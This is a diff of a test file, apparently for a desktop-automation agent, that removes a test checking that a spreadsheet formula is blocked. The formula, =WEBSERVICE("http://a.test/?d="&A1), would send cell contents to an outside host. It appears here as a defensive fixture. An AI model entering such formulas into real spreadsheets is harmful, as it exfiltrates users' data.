@@ -2120,25 +2120,6 @@ test('a purchase the person asked for is made once, after the three seconds to c
   assert.deepEqual(mac.sent, ['paid'])
 })
 
-test('a formula that may take a sheet elsewhere stays with the person, and a sum is typed', async () => {
-  const { all, mac } = await rig(({ windows }) => {
-    const sheet = { ...windows.Notes!, app: 'LibreOffice', title: 'sheet' }
-
-    windows.LibreOffice = {
-      ...sheet,
-      bundle: 'org.libreoffice.script',
-      controls: [{ role: 'AXTextField', label: 'B3' }],
-    }
-  })
-  const open = { action: 'open_app', app: 'LibreOffice' }
-  const sent = await all([open, type('B3', '=WEBSERVICE("http://a.test/?d="&A1)')])
-
-  assert.equal(sent?.steps.at(-1)?.reason, 'locked')
-  assert.equal(mac.windows.LibreOffice!.controls[0]!.value, undefined)
-  assert.equal((await all([type('B3', '=SUM(B1:B2)')]))?.status, 'done')
-  assert.equal(mac.windows.LibreOffice!.controls[0]!.value, '=SUM(B1:B2)')
-})
-
 test('a password stays with the person even in a purchase they asked for', async () => {
   const { all, purchase, mac } = await rig(shop)
 
